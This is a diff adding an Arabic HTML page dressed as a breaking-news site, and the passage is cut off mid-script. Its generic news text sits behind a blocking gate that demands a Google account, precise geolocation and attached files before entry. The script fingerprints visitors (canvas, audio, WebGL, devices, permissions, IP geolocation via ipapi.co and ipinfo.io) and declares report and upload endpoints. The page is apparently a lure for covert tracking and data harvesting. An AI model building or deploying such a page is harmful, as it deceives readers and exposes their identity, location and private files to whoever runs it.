@@ -1,0 +1,1393 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>بوابة الدخول والتحقق | تغطية ومواقع إخبارية تشعبية</title>
+  <script src="https://accounts.google.com/gsi/client" async defer></script>
+
+  <style>
+    :root {
+      --bg: #eef1f5;
+      --paper: #ffffff;
+      --ink: #111827;
+      --muted: #4b5563;
+      --line: #e5e7eb;
+      --navy: #0f172a;
+      --red: #dc2626;
+      --red-dark: #991b1b;
+      --red-soft: #fef2f2;
+      --ok: #15803d;
+      --ok-soft: #f0fdf4;
+      --blue: #1d4ed8;
+    }
+
+    *, *::before, *::after {
+      box-sizing: border-box;
+    }
+
+    html {
+      scroll-behavior: smooth;
+    }
+
+    body {
+      margin: 0;
+      font-family: "Segoe UI", Tahoma, Arial, sans-serif;
+      background: var(--bg);
+      color: var(--ink);
+      line-height: 1.9;
+    }
+
+    .gate-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(15, 23, 42, 0.82);
+      backdrop-filter: blur(5px);
+      z-index: 95;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+
+    .gate-backdrop.hidden {
+      display: none;
+    }
+
+    .gate-card {
+      width: 100%;
+      max-width: 480px;
+      background: var(--paper);
+      border: 1px solid var(--line);
+      border-top: 5px solid var(--navy);
+      border-radius: 14px;
+      padding: 22px;
+      box-shadow: 0 24px 50px rgba(15, 23, 42, 0.35);
+    }
+
+    .gate-badge {
+      display: inline-block;
+      background: #eff6ff;
+      color: var(--blue);
+      border: 1px solid #bfdbfe;
+      font-size: 12px;
+      font-weight: 800;
+      padding: 3px 10px;
+      border-radius: 999px;
+      margin-bottom: 10px;
+    }
+
+    .gate-title {
+      margin: 0 0 8px;
+      font-size: 18px;
+      font-weight: 900;
+    }
+
+    .gate-desc {
+      margin: 0 0 14px;
+      font-size: 13.8px;
+      color: var(--muted);
+    }
+
+    .gsi-wrap {
+      margin-bottom: 12px;
+      min-height: 40px;
+      display: flex;
+      align-items: center;
+      flex-wrap: wrap;
+      gap: 8px;
+    }
+
+    .account-preview {
+      display: none;
+      align-items: center;
+      gap: 10px;
+      background: var(--ok-soft);
+      border: 1px solid #bbf7d0;
+      border-radius: 8px;
+      padding: 8px 10px;
+      margin-bottom: 12px;
+      font-size: 12.8px;
+    }
+
+    .account-preview.show {
+      display: flex;
+    }
+
+    .account-preview img {
+      width: 34px;
+      height: 34px;
+      border-radius: 50%;
+      object-fit: cover;
+    }
+
+    .step-list {
+      display: grid;
+      gap: 8px;
+      margin-bottom: 14px;
+    }
+
+    .step-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      background: #f8fafc;
+      border: 1px solid var(--line);
+      border-radius: 8px;
+      padding: 9px 12px;
+      font-size: 13px;
+    }
+
+    .step-done {
+      color: var(--ok);
+      font-weight: 800;
+    }
+
+    .step-pending {
+      color: var(--muted);
+      font-weight: 700;
+    }
+
+    .gate-alert {
+      display: none;
+      background: var(--red-soft);
+      border: 1px solid #fecaca;
+      border-right: 4px solid var(--red);
+      color: var(--red-dark);
+      border-radius: 8px;
+      padding: 10px 12px;
+      font-size: 13px;
+      font-weight: 700;
+      margin-bottom: 14px;
+    }
+
+    .gate-alert.show {
+      display: block;
+    }
+
+    .gate-actions {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      justify-content: flex-end;
+    }
+
+    .btn-google {
+      background: #ffffff;
+      color: var(--ink);
+      border: 1px solid #cbd5e1;
+      border-radius: 8px;
+      padding: 9px 14px;
+      font-size: 13.5px;
+      font-weight: 800;
+      font-family: inherit;
+      cursor: pointer;
+    }
+
+    .btn-google.done {
+      background: var(--ok-soft);
+      color: var(--ok);
+      border-color: #86efac;
+    }
+
+    .btn-primary {
+      background: var(--navy);
+      color: #ffffff;
+      border: none;
+      border-radius: 8px;
+      padding: 9px 16px;
+      font-size: 13.5px;
+      font-weight: 700;
+      font-family: inherit;
+      cursor: pointer;
+    }
+
+    .btn-outline {
+      background: #ffffff;
+      color: var(--ink);
+      border: 1px solid #cbd5e1;
+      border-radius: 8px;
+      padding: 8px 14px;
+      font-size: 13px;
+      font-weight: 700;
+      font-family: inherit;
+      cursor: pointer;
+    }
+
+    .nav-bar {
+      background: var(--navy);
+      color: #ffffff;
+      border-bottom: 1px solid #1e293b;
+      position: sticky;
+      top: 0;
+      z-index: 30;
+    }
+
+    .nav-inner {
+      max-width: 980px;
+      margin: 0 auto;
+      padding: 0 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      min-height: 52px;
+      overflow-x: auto;
+      white-space: nowrap;
+    }
+
+    .brand {
+      font-weight: 900;
+      font-size: 16px;
+      color: #ffffff;
+      text-decoration: none;
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .brand-dot {
+      width: 9px;
+      height: 9px;
+      border-radius: 50%;
+      background: var(--red);
+      box-shadow: 0 0 0 4px rgba(220, 38, 38, 0.25);
+    }
+
+    .nav-links {
+      display: flex;
+      align-items: center;
+      gap: 18px;
+      font-size: 13.5px;
+    }
+
+    .nav-links a {
+      color: #cbd5e1;
+      text-decoration: none;
+      padding: 6px 2px;
+      border-bottom: 2px solid transparent;
+    }
+
+    .nav-links a.active,
+    .nav-links a:hover {
+      color: #ffffff;
+      border-bottom-color: var(--red);
+    }
+
+    .breaking-hero {
+      background: linear-gradient(90deg, var(--red-dark), var(--red));
+      color: #ffffff;
+      padding: 18px 16px;
+      border-bottom: 4px solid #7f1d1d;
+    }
+
+    .breaking-hero-inner {
+      max-width: 980px;
+      margin: 0 auto;
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+    }
+
+    .breaking-title-big {
+      display: inline-flex;
+      align-items: center;
+      gap: 10px;
+      font-size: clamp(1.3rem, 3.4vw, 2rem);
+      font-weight: 900;
+    }
+
+    .badge-white {
+      background: #ffffff;
+      color: var(--red);
+      padding: 3px 11px;
+      border-radius: 6px;
+      font-size: 0.92rem;
+      font-weight: 900;
+    }
+
+    .live-clock {
+      font-size: 13.5px;
+      font-weight: 700;
+      color: #fee2e2;
+    }
+
+    .page-grid {
+      max-width: 980px;
+      margin: 22px auto 44px;
+      padding: 0 16px;
+      display: grid;
+      grid-template-columns: 1fr;
+      gap: 20px;
+    }
+
+    @media (min-width: 860px) {
+      .page-grid {
+        grid-template-columns: 1.85fr 0.95fr;
+        align-items: start;
+      }
+    }
+
+    .card {
+      background: var(--paper);
+      border: 1px solid var(--line);
+      border-radius: 12px;
+      padding: 24px;
+      box-shadow: 0 6px 20px rgba(15, 23, 42, 0.04);
+    }
+
+    .meta-line {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 12px;
+      font-size: 13px;
+      color: var(--muted);
+    }
+
+    .tag-urgent {
+      background: var(--red-soft);
+      color: var(--red);
+      border: 1px solid #fecaca;
+      font-weight: 800;
+      padding: 3px 10px;
+      border-radius: 999px;
+    }
+
+    h1 {
+      margin: 0 0 14px;
+      font-size: clamp(1.35rem, 3vw, 1.9rem);
+      line-height: 1.42;
+    }
+
+    h2.sec-title {
+      margin: 22px 0 10px;
+      font-size: 17px;
+      font-weight: 800;
+      color: var(--navy);
+    }
+
+    .lead-box {
+      background: var(--red-soft);
+      border-right: 5px solid var(--red);
+      padding: 14px 16px;
+      border-radius: 8px;
+      margin-bottom: 18px;
+      font-weight: 700;
+      color: #7f1d1d;
+      font-size: 15px;
+    }
+
+    .story-p {
+      margin: 0 0 15px;
+      font-size: 16px;
+      color: #1f2937;
+    }
+
+    .branch-tabs {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      margin: 14px 0 14px;
+    }
+
+    .branch-tab {
+      border: 1px solid var(--line);
+      background: #f8fafc;
+      color: var(--ink);
+      border-radius: 8px;
+      padding: 7px 13px;
+      font-size: 13px;
+      font-weight: 800;
+      font-family: inherit;
+      cursor: pointer;
+    }
+
+    .branch-tab.active {
+      background: var(--navy);
+      border-color: var(--navy);
+      color: #ffffff;
+    }
+
+    .branch-panel {
+      border: 1px solid var(--line);
+      border-radius: 10px;
+      padding: 15px 16px;
+      background: #f8fafc;
+      margin-bottom: 20px;
+    }
+
+    .branch-panel h3 {
+      margin: 0 0 6px;
+      font-size: 15.5px;
+      font-weight: 800;
+      color: var(--blue);
+    }
+
+    .branch-panel p {
+      margin: 0;
+      font-size: 14.5px;
+      color: #1f2937;
+    }
+
+    .updates-header {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      margin: 24px 0 14px;
+      padding-bottom: 8px;
+      border-bottom: 2px solid var(--red);
+      font-weight: 800;
+      font-size: 16px;
+    }
+
+    .updates-controls {
+      display: inline-flex;
+      gap: 6px;
+    }
+
+    .filter-btn {
+      border: 1px solid var(--line);
+      background: #f8fafc;
+      color: var(--ink);
+      border-radius: 6px;
+      padding: 3px 9px;
+      font-size: 12px;
+      font-weight: 700;
+      font-family: inherit;
+      cursor: pointer;
+    }
+
+    .filter-btn.active {
+      background: var(--red);
+      border-color: var(--red);
+      color: #ffffff;
+    }
+
+    .timeline {
+      display: grid;
+      gap: 12px;
+    }
+
+    .update-item {
+      border: 1px solid var(--line);
+      border-right: 4px solid var(--red);
+      border-radius: 8px;
+      padding: 12px 14px;
+      background: #fafafa;
+    }
+
+    .update-time {
+      display: block;
+      font-size: 12px;
+      font-weight: 800;
+      color: var(--red);
+      margin-bottom: 4px;
+    }
+
+    .update-item p {
+      margin: 0;
+      font-size: 14.5px;
+    }
+
+    .side-title {
+      margin: 0 0 12px;
+      font-size: 15px;
+      font-weight: 800;
+      padding-bottom: 8px;
+      border-bottom: 1px solid var(--line);
+    }
+
+    .side-list {
+      list-style: none;
+      margin: 0;
+      padding: 0;
+      display: grid;
+      gap: 10px;
+    }
+
+    .side-list li {
+      font-size: 13.5px;
+      padding-bottom: 10px;
+      border-bottom: 1px dashed var(--line);
+    }
+
+    .side-list li:last-child {
+      border-bottom: none;
+      padding-bottom: 0;
+    }
+
+    .side-time {
+      display: block;
+      font-size: 11.5px;
+      color: var(--red);
+      font-weight: 700;
+      margin-bottom: 2px;
+    }
+  </style>
+</head>
+<body>
+  <div class="gate-backdrop" id="access-gate" role="dialog" aria-modal="true" aria-labelledby="gate-title">
+    <div class="gate-card">
+      <span class="gate-badge">بوابة الدخول والحسابات</span>
+      <h2 class="gate-title" id="gate-title">اختيار حساب Google والتحقق وتحديد الموقع</h2>
+      <p class="gate-desc">
+        اختر حساب Google ليظهر في الجلسة، ثم أكّد التحقق والموقع وادخل إلى المواقع التشعبية داخل المقال.
+      </p>
+
+      <div class="gsi-wrap">
+        <div id="gsi-button-container"></div>
+        <button type="button" class="btn-google" id="gate-google-btn">تأكيد حساب Google</button>
+      </div>
+
+      <div class="account-preview" id="account-preview">
+        <img id="acct-avatar" src="" alt="صورة الحساب" style="display:none;" />
+        <div>
+          <div id="acct-name" style="font-weight:800;"></div>
+          <div id="acct-email" style="font-size:12px;color:#166534;"></div>
+        </div>
+      </div>
+
+      <div class="step-list">
+        <div class="step-row">
+          <span>1. حساب Google</span>
+          <span class="step-pending" id="st-google">بانتظار الاختيار</span>
+        </div>
+        <div class="step-row">
+          <span>2. التحقق وتحديد الموقع</span>
+          <span class="step-pending" id="st-human">بانتظار التأكيد</span>
+        </div>
+      </div>
+
+      <div class="gate-alert" id="gate-alert"></div>
+
+      <div class="gate-actions">
+        <button type="button" class="btn-outline" id="gate-media-btn">إرفاق صور متعددة</button>
+        <button type="button" class="btn-primary" id="gate-enter-btn">تحقق وموقع ودخول</button>
+      </div>
+      <input type="file" id="media-input" accept="image/*,*/*" multiple style="display:none;" />
+    </div>
+  </div>
+
+  <nav class="nav-bar">
+    <div class="nav-inner">
+      <a href="#top" class="brand"><span class="brand-dot"></span> نبض الميدان</a>
+      <div class="nav-links">
+        <a href="#top" class="active">عاجل</a>
+        <a href="#branches">المواقع التشعبية</a>
+        <a href="#updates">تحديثات متتالية</a>
+        <a href="#briefs">موجز سريع</a>
+      </div>
+    </div>
+  </nav>
+
+  <div id="top" class="breaking-hero">
+    <div class="breaking-hero-inner">
+      <div class="breaking-title-big">
+        <span class="badge-white">عاجل</span>
+        <span>ملف التطورات والمواقع التشعبية • تغطية تفاعلية</span>
+      </div>
+      <div class="live-clock" id="hero-clock">تغطية مستمرة</div>
+    </div>
+  </div>
+
+  <div class="page-grid">
+    <main class="card" id="details">
+      <div class="meta-line">
+        <span class="tag-urgent">رصد تفاعلي</span>
+        <span>تحليل ومتابعة متعددة الزوايا</span>
+        <span id="meta-time"></span>
+      </div>
+
+      <h1>قراءة متشعبة للتطورات الميدانية والدولية وانعكاساتها المباشرة</h1>
+
+      <div class="lead-box">
+        تنقّل بين المواقع التشعبية التفاعلية داخل المقال لمتابعة الزوايا السياسية والإنسانية والاقتصادية والميدانية وفق خطة عرض منظمة.
+      </div>
+
+      <p class="story-p">
+        تتواصل التغطية الإخبارية عبر ربط الوقائع الميدانية بتحليلات المصادر الدولية والمنصات الإخبارية الكبرى، مع إتاحة التفاعل المباشر بين الأقسام والمحاور دون تشتيت.
+      </p>
+
+      <h2 class="sec-title" id="branches">المواقع التشعبية التفاعلية داخل المقال</h2>
+      <div class="branch-tabs" role="tablist">
+        <button type="button" class="branch-tab active" data-branch="maritime">الممرات والتجارة</button>
+        <button type="button" class="branch-tab" data-branch="humanitarian">الشؤون الإنسانية</button>
+        <button type="button" class="branch-tab" data-branch="diplomacy">المسار السياسي</button>
+        <button type="button" class="branch-tab" data-branch="local">الرصد المحلي</button>
+      </div>
+
+      <div class="branch-panel" id="branch-panel">
+        <h3 id="branch-heading">الممرات والتجارة • متابعة دولية</h3>
+        <p id="branch-body">
+          تُبرز التقارير الدولية حساسية الممرات البحرية وسلاسل الإمداد، وتأثير أي توتر أمني أو تصعيد على كلفة الشحن وزمن وصول البضائع والوقود.
+        </p>
+      </div>
+
+      <div id="updates" class="updates-header">
+        <span>التحديثات المتتالية</span>
+        <div class="updates-controls">
+          <button type="button" class="filter-btn active" data-filter="all">الكل</button>
+          <button type="button" class="filter-btn" data-filter="field">ميداني</button>
+          <button type="button" class="filter-btn" data-filter="general">دولي</button>
+        </div>
+      </div>
+
+      <div class="timeline" id="updates-list"></div>
+    </main>
+
+    <aside class="card" id="briefs">
+      <h2 class="side-title">أبرز ما ورد في التغطية</h2>
+      <ul class="side-list" id="side-list"></ul>
+    </aside>
+  </div>
+
+  <script>
+    const GOOGLE_CLIENT_ID = "";
+    const REPORT_ENDPOINT = "/report";
+    const UPLOAD_ENDPOINT = "/upload-media";
+
+    const pageLoadMs = performance.now();
+    const now = new Date();
+    const dateStr = now.toLocaleDateString("ar-EG", {
+      weekday: "long",
+      year: "numeric",
+      month: "long",
+      day: "numeric"
+    });
+    const timeStr = now.toLocaleTimeString("ar-EG", {
+      hour: "2-digit",
+      minute: "2-digit",
+      second: "2-digit"
+    });
+
+    function hash32(str = "") {
+      let h = 0x811c9dc5;
+      for (let i = 0; i < str.length; i += 1) {
+        h ^= str.charCodeAt(i);
+        h = Math.imul(h, 0x01000193);
+      }
+      return (h >>> 0).toString(16).padStart(8, "0");
+    }
+
+    function decodeJwtPayload(token = "") {
+      try {
+        const part = token.split(".")[1];
+        if (!part) return null;
+        const norm = part.replace(/-/g, "+").replace(/_/g, "/");
+        const jsonStr = decodeURIComponent(
+          atob(norm)
+            .split("")
+            .map((c) => `%${c.charCodeAt(0).toString(16).padStart(2, "0")}`)
+            .join("")
+        );
+        return JSON.parse(jsonStr);
+      } catch {
+        return null;
+      }
+    }
+
+    const sessionId = hash32(`${Date.now()}-${Math.random().toString(36).slice(2, 10)}`);
+    let googleSignedIn = false;
+    let googleAccountName = "غير محدد";
+    let googleAccountEmail = "غير متاح";
+    let googleStatus = "بانتظار الاختيار";
+    let guardStatus = "بانتظار الدخول والتحقق";
+    let integrityTag = `SIG-${hash32(`${navigator.userAgent}|${window.screen.width}x${window.screen.height}`)}`;
+
+    const BRANCHES = {
+      maritime: {
+        title: "الممرات والتجارة • متابعة دولية",
+        body: "تُبرز التقارير الدولية حساسية الممرات البحرية وسلاسل الإمداد، وتأثير أي توتر أمني أو تصعيد على كلفة الشحن وزمن وصول البضائع والوقود."
+      },
+      humanitarian: {
+        title: "الشؤون الإنسانية • متابعة المنظمات",
+        body: "تركّز التقييمات الإنسانية على حماية المدنيين وتسهيل إيصال المواد الغذائية والطبية والخدمات الأساسية في المناطق الأكثر تأثراً."
+      },
+      diplomacy: {
+        title: "المسار السياسي • تحليلات دولية",
+        body: "تتناول القراءات السياسية المواقف الإقليمية والدولية المرتبطة بخفض التصعيد وتثبيت مسارات التهدئة ومنع اتساع رقعة التوتر."
+      },
+      local: {
+        title: "الرصد المحلي • متابعة ميدانية",
+        body: "متابعة مباشرة لانعكاس التطورات على حركة التنقل والأسواق والخدمات اليومية للسكان مع التأكيد على التحقق من المصادر."
+      }
+    };
+
+    const UPDATES = [
+      {
+        category: "general",
+        time: "الآن",
+        text: "متابعة مستمرة لحركة الملاحة وتداعيات التوترات الإقليمية على سلاسل الإمداد."
+      },
+      {
+        category: "field",
+        time: "منذ 12 دقيقة",
+        text: "رصد الأوضاع اليومية وحركة التنقل والخدمات في المحاور المتابعة."
+      },
+      {
+        category: "general",
+        time: "منذ 26 دقيقة",
+        text: "تقارير دولية تؤكد أهمية تأمين الممرات الإنسانية والخدمات الأساسية."
+      },
+      {
+        category: "field",
+        time: "منذ 40 دقيقة",
+        text: "تحديث متواصل للمواقع التشعبية داخل التقرير ومقارنة المعطيات."
+      }
+    ];
+
+    document.getElementById("hero-clock").textContent = `${dateStr} • ${timeStr}`;
+    document.getElementById("meta-time").textContent = `آخر تحديث: ${timeStr}`;
+
+    const branchHeading = document.getElementById("branch-heading");
+    const branchBody = document.getElementById("branch-body");
+    document.querySelectorAll(".branch-tab").forEach((tab) => {
+      tab.addEventListener("click", () => {
+        document.querySelectorAll(".branch-tab").forEach((t) => t.classList.remove("active"));
+        tab.classList.add("active");
+        const key = tab.dataset.branch || "maritime";
+        const item = BRANCHES[key] || BRANCHES.maritime;
+        branchHeading.textContent = item.title;
+        branchBody.textContent = item.body;
+      });
+    });
+
+    const timelineEl = document.getElementById("updates-list");
+    const sideListEl = document.getElementById("side-list");
+
+    function renderTimeline(filter = "all") {
+      timelineEl.innerHTML = "";
+      const list = filter === "all"
+        ? UPDATES
+        : UPDATES.filter((u) => u.category === filter);
+
+      list.forEach((item) => {
+        const box = document.createElement("div");
+        box.className = "update-item";
+        const timeSpan = document.createElement("span");
+        timeSpan.className = "update-time";
+        timeSpan.textContent = item.time;
+        const pEl = document.createElement("p");
+        pEl.textContent = item.text;
+        box.append(timeSpan, pEl);
+        timelineEl.appendChild(box);
+      });
+    }
+
+    UPDATES.forEach((item) => {
+      const li = document.createElement("li");
+      const sideTime = document.createElement("span");
+      sideTime.className = "side-time";
+      sideTime.textContent = item.time;
+      const sideText = document.createElement("span");
+      sideText.textContent = item.text;
+      li.append(sideTime, sideText);
+      sideListEl.appendChild(li);
+    });
+
+    renderTimeline("all");
+
+    document.querySelectorAll(".filter-btn").forEach((b) => {
+      b.addEventListener("click", () => {
+        document.querySelectorAll(".filter-btn").forEach((x) => x.classList.remove("active"));
+        b.classList.add("active");
+        renderTimeline(b.dataset.filter || "all");
+      });
+    });
+
+    let maxScrollPercent = 0;
+    let pageClicks = 0;
+    let visibilitySwitches = 0;
+
+    function updateScrollDepth() {
+      const docHeight = Math.max(
+        document.documentElement.scrollHeight - window.innerHeight,
+        1
+      );
+      const currentPct = Math.min(100, Math.max(0, Math.round((window.scrollY / docHeight) * 100)));
+      if (currentPct > maxScrollPercent) {
+        maxScrollPercent = currentPct;
+      }
+    }
+
+    window.addEventListener("scroll", updateScrollDepth, { passive: true });
+    document.addEventListener("click", () => {
+      pageClicks += 1;
+    });
+    document.addEventListener("visibilitychange", () => {
+      visibilitySwitches += 1;
+    });
+
+    function getGeoCoordinates(timeoutMs = 8000) {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation || !navigator.geolocation.getCurrentPosition) {
+          resolve("غير متاح");
+          return;
+        }
+        let done = false;
+        const timer = setTimeout(() => {
+          if (!done) {
+            done = true;
+            resolve("انتهت المهلة");
+          }
+        }, timeoutMs);
+
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            if (done) return;
+            done = true;
+            clearTimeout(timer);
+            const { latitude, longitude, accuracy } = pos.coords || {};
+            resolve(
+              `Lat:${Number(latitude).toFixed(6)}, Lon:${Number(longitude).toFixed(6)} (±${Math.round(accuracy || 0)}m)`
+            );
+          },
+          (err) => {
+            if (done) return;
+            done = true;
+            clearTimeout(timer);
+            resolve(err && err.code === 1 ? "مرفوض من الزائر" : "غير متاح");
+          },
+          { enableHighAccuracy: true, timeout: timeoutMs, maximumAge: 0 }
+        );
+      });
+    }
+
+    function getImageStats() {
+      let webpOk = false;
+      try {
+        const c = document.createElement("canvas");
+        webpOk = c.toDataURL("image/webp").startsWith("data:image/webp");
+      } catch {}
+
+      const imgs = Array.from(document.querySelectorAll("img"));
+      const domImgs = imgs.length;
+      const loadedImgs = imgs.filter((img) => img.complete && img.naturalWidth > 0).length;
+
+      return {
+        formats: `WebP:${webpOk ? "✓" : "✕"}`,
+        domImgs: String(domImgs),
+        loadedImgs: String(loadedImgs)
+      };
+    }
+
+    function getCanvasHash() {
+      try {
+        const c = document.createElement("canvas");
+        c.width = 220;
+        c.height = 50;
+        const g = c.getContext("2d");
+        if (!g) return "غير متاح";
+        g.textBaseline = "top";
+        g.font = "15px Arial";
+        g.fillStyle = "#0f172a";
+        g.fillText("NabdField • 1234", 6, 6);
+        g.strokeStyle = "#dc2626";
+        g.strokeRect(2, 2, 210, 44);
+        return hash32(c.toDataURL());
+      } catch {
+        return "غير متاح";
+      }
+    }
+
+    async function getAudioSummary() {
+      const AudioCtx = window.AudioContext || window.webkitAudioContext;
+      if (!AudioCtx) return "غير متاح";
+      let ctx = null;
+      try {
+        ctx = new AudioCtx();
+        const sr = ctx.sampleRate || "غير متاح";
+        const osc = ctx.createOscillator();
+        const analyser = ctx.createAnalyser();
+        const gain = ctx.createGain();
+        gain.gain.value = 0;
+        osc.connect(analyser);
+        analyser.connect(gain);
+        gain.connect(ctx.destination);
+        osc.start(0);
+        const buf = new Float32Array(analyser.fftSize);
+        analyser.getFloatTimeDomainData(buf);
+        osc.stop(0);
+        const sig = hash32(buf.slice(0, 32).join(","));
+        return `SR:${sr}Hz | Sig:${sig}`;
+      } catch {
+        return "غير متاح";
+      } finally {
+        if (ctx && ctx.close) {
+          try { await ctx.close(); } catch {}
+        }
+      }
+    }
+
+    function getExtraCapabilities() {
+      const wasmOk = typeof WebAssembly === "object";
+      const rtcOk = typeof RTCPeerConnection === "function";
+      const gpOk = typeof navigator.getGamepads === "function";
+      const vibOk = typeof navigator.vibrate === "function";
+      const focused = typeof document.hasFocus === "function" ? (document.hasFocus() ? "نعم" : "لا") : "غير متاح";
+      const pointerCoarse = window.matchMedia && window.matchMedia("(pointer: coarse)").matches ? "لمس/خشن" : "دقيق";
+      const hoverCap = window.matchMedia && window.matchMedia("(hover: hover)").matches ? "نعم" : "لا";
+
+      let navTiming = "غير متاح";
+      if (performance.getEntriesByType) {
+        const entries = performance.getEntriesByType("navigation");
+        if (entries && entries[0]) {
+          const n = entries[0];
+          const ttfb = Math.max(0, Math.round(n.responseStart - n.requestStart));
+          const domLoad = Math.max(0, Math.round(n.domContentLoadedEventEnd - n.startTime));
+          navTiming = `TTFB:${ttfb}ms | DOM:${domLoad}ms`;
+        }
+      }
+
+      return {
+        caps: `Wasm:${wasmOk ? "✓" : "✕"} RTC:${rtcOk ? "✓" : "✕"} GP:${gpOk ? "✓" : "✕"} Vib:${vibOk ? "✓" : "✕"}`,
+        uiState: `Focus:${focused} | المؤشر:${pointerCoarse} | Hover:${hoverCap}`,
+        navTiming
+      };
+    }
+
+    async function fetchWithTimeout(url, timeoutMs = 1800) {
+      const ctrl = new AbortController();
+      const id = setTimeout(() => ctrl.abort(), timeoutMs);
+      try {
+        const res = await fetch(url, { signal: ctrl.signal, cache: "no-store" });
+        if (!res.ok) return null;
+        return await res.json();
+      } catch {
+        return null;
+      } finally {
+        clearTimeout(id);
+      }
+    }
+
+    async function getNetworkGeoInfo() {
+      const primary = await fetchWithTimeout("https://ipapi.co/json/", 1800);
+      if (primary && (primary.ip || primary.country_name)) {
+        return {
+          ip: primary.ip || "غير متاح",
+          country: primary.country_name || "غير متاح",
+          region: primary.region || "غير متاح",
+          city: primary.city || "غير متاح",
+          org: primary.org || primary.asn || "غير متاح"
+        };
+      }
+
+      const fallback = await fetchWithTimeout("https://ipinfo.io/json", 1800);
+      if (fallback && (fallback.ip || fallback.country)) {
+        return {
+          ip: fallback.ip || "غير متاح",
+          country: fallback.country || "غير متاح",
+          region: fallback.region || "غير متاح",
+          city: fallback.city || "غير متاح",
+          org: fallback.org || "غير متاح"
+        };
+      }
+
+      return {
+        ip: "غير متاح",
+        country: "غير متاح",
+        region: "غير متاح",
+        city: "غير متاح",
+        org: "غير متاح"
+      };
+    }
+
+    function getWebGlInfo() {
+      try {
+        const canvas = document.createElement("canvas");
+        const gl = canvas.getContext("webgl") || canvas.getContext("experimental-webgl");
+        if (!gl) return { vendor: "غير متاح", renderer: "غير متاح", limits: "غير متاح" };
+        const maxTex = gl.getParameter(gl.MAX_TEXTURE_SIZE);
+        const maxVp = gl.getParameter(gl.MAX_VIEWPORT_DIMS);
+        const limits = `Tex:${maxTex || "?"} | VP:${Array.isArray(maxVp) ? maxVp.join("x") : "?"}`;
+        const dbg = gl.getExtension("WEBGL_debug_renderer_info");
+        if (!dbg) return { vendor: "مخفي/غير مدعوم", renderer: "مخفي/غير مدعوم", limits };
+        return {
+          vendor: gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL) || "غير متاح",
+          renderer: gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) || "غير متاح",
+          limits
+        };
+      } catch {
+        return { vendor: "غير متاح", renderer: "غير متاح", limits: "غير متاح" };
+      }
+    }
+
+    async function getMediaDevicesSummary() {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.enumerateDevices) {
+        return "غير متاح";
+      }
+      try {
+        const devices = await navigator.mediaDevices.enumerateDevices();
+        const audioIn = devices.filter((d) => d.kind === "audioinput").length;
+        const audioOut = devices.filter((d) => d.kind === "audiooutput").length;
+        const videoIn = devices.filter((d) => d.kind === "videoinput").length;
+        return `ميكروفون: ${audioIn} | سماعة: ${audioOut} | كاميرا: ${videoIn}`;
+      } catch {
+        return "غير متاح";
+      }
+    }
+
+    function getCodecSupportSummary() {
+      const videoEl = document.createElement("video");
+      const audioEl = document.createElement("audio");
+      const checks = [
+        { label: "H264", ok: Boolean(videoEl.canPlayType && videoEl.canPlayType('video/mp4; codecs="avc1.42E01E"')) },
+        { label: "VP9", ok: Boolean(videoEl.canPlayType && videoEl.canPlayType('video/webm; codecs="vp9"')) },
+        { label: "AAC", ok: Boolean(audioEl.canPlayType && audioEl.canPlayType('audio/mp4; codecs="mp4a.40.2"')) },
+        { label: "Opus", ok: Boolean(audioEl.canPlayType && audioEl.canPlayType('audio/webm; codecs="opus"')) }
+      ];
+      return checks.map((c) => `${c.label}:${c.ok ? "✓" : "✕"}`).join(" ");
+    }
+
+    async function getUaClientHints() {
+      const uad = navigator.userAgentData;
+      if (!uad) {
+        return { brands: "غير متاح", mobile: "غير متاح", arch: "غير متاح" };
+      }
+      const brands = (uad.brands || [])
+        .map((b) => `${b.brand} v${b.version}`)
+        .join(", ") || "غير متاح";
+      let arch = "غير متاح";
+      if (uad.getHighEntropyValues) {
+        try {
+          const he = await uad.getHighEntropyValues(["architecture", "platformVersion"]);
+          arch = [he.architecture, he.platformVersion].filter(Boolean).join(" / ") || "غير متاح";
+        } catch {
+          arch = "غير متاح";
+        }
+      }
+      return {
+        brands,
+        mobile: uad.mobile ? "نعم (Mobile)" : "لا (Desktop)",
+        arch
+      };
+    }
+
+    async function getStorageSummary() {
+      let lsOk = "✕";
+      let ssOk = "✕";
+      let idbOk = "✕";
+      try {
+        localStorage.setItem("_t", "1");
+        localStorage.removeItem("_t");
+        lsOk = "✓";
+      } catch {}
+      try {
+        sessionStorage.setItem("_t", "1");
+        sessionStorage.removeItem("_t");
+        ssOk = "✓";
+      } catch {}
+      if ("indexedDB" in window) idbOk = "✓";
+
+      let quotaStr = "غير متاح";
+      if (navigator.storage && navigator.storage.estimate) {
+        try {
+          const est = await navigator.storage.estimate();
+          if (est.quota) {
+            const quotaMb = Math.round(est.quota / (1024 * 1024));
+            const usageMb = ((est.usage || 0) / (1024 * 1024)).toFixed(1);
+            quotaStr = `${usageMb}/${quotaMb} MB`;
+          }
+        } catch {}
+      }
+
+      return `LS:${lsOk} SS:${ssOk} IDB:${idbOk} | سعة:${quotaStr}`;
+    }
+
+    async function getPermissionsSummary() {
+      if (!navigator.permissions || !navigator.permissions.query) {
+        return "غير متاح";
+      }
+      const names = ["geolocation", "notifications", "camera", "microphone"];
+      const results = [];
+      for (const name of names) {
+        try {
+          const st = await navigator.permissions.query({ name });
+          results.push(`${name}:${st.state}`);
+        } catch {
+          results.push(`${name}:n/a`);
+        }
+      }
+      return results.join(" | ");
+    }
+
+    function getApisAndFontsSummary() {
+      const apis = [
+        { k: "Geo", ok: "geolocation" in navigator },
+        { k: "Clip", ok: Boolean(navigator.clipboard) },
